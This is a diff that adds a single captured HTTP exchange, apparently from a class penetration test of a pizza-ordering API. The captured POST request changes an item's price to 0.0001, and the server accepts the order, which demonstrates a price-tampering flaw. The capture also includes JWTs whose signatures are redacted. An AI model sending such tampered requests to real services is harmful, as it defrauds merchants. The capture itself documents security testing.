@@ -1,0 +1,20 @@
+HttpRequestResponse{httpRequest=POST /api/order HTTP/1.1
+Host: pizza-service.smhulme.click
+User-Agent: pentest
+Content-Type: application/json
+Content-Length: 90
+Authorization: Bearer eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJuYW1lIjoiUGVudGVzdCBEaW5lciIsImVtYWlsIjoicGVudGVzdEBqd3QuY29tIiwicm9sZXMiOlt7InJvbGUiOiJkaW5lciJ9XSwiaWQiOjEwLCJpYXQiOjE3OTY2OTYzOTB9.<REDACTED_SIGNATURE>
+Connection: close
+
+{"franchiseId":1,"storeId":1,"items":[{"menuId":1,"description":"Veggie","price":0.0001}]}, httpResponse=HTTP/2 200 OK
+Date: Tue, 08 Dec 2026 02:25:02 GMT
+Content-Type: application/json; charset=utf-8
+Content-Length: 1265
+X-Powered-By: Express
+Access-Control-Allow-Origin: *
+Access-Control-Allow-Methods: GET, POST, PUT, DELETE
+Access-Control-Allow-Headers: Content-Type, Authorization
+Access-Control-Allow-Credentials: true
+Etag: W/"4f1-w3rShrJHBOMusZyel9GEsdO8hVg"
+
+{"order":{"franchiseId":1,"storeId":1,"items":[{"menuId":1,"description":"Veggie","price":0.0001}],"id":1111},"jwt":"eyJpYXQiOjE3OTY2OTY3MDIsImV4cCI6MTc5Njc4MzEwMiwiaXNzIjoiY3MzMjkuY2xpY2siLCJhbGciOiJSUzI1NiIsImtpZCI6Ik9TcF94VzhlM3kwNk1KS3ZIeW9sRFZMaXZXX2hnTWxhcFZSUVFQVndiY0UifQ.eyJ2ZW5kb3IiOnsiaWQiOiJzbWh1bG1lIiwibmFtZSI6IlNoYXduIEh1bG1lIn0sImRpbmVyIjp7ImlkIjoxMCwibmFtZSI6IlBlbnRlc3QgRGluZXIiLCJlbWFpbCI6InBlbnRlc3RAand0LmNvbSJ9LCJvcmRlciI6eyJmcmFuY2hpc2VJZCI6MSwic3RvcmVJZCI6MSwiaXRlbXMiOlt7Im1lbnVJZCI6MSwiZGVzY3JpcHRpb24iOiJWZWdnaWUiLCJwcmljZSI6MC4wMDAxfV0sImlkIjoxMTExfX0.<REDACTED_SIGNATURE>"}, messageAnnotations=Annotations{comment='', highlightColor=NONE}}
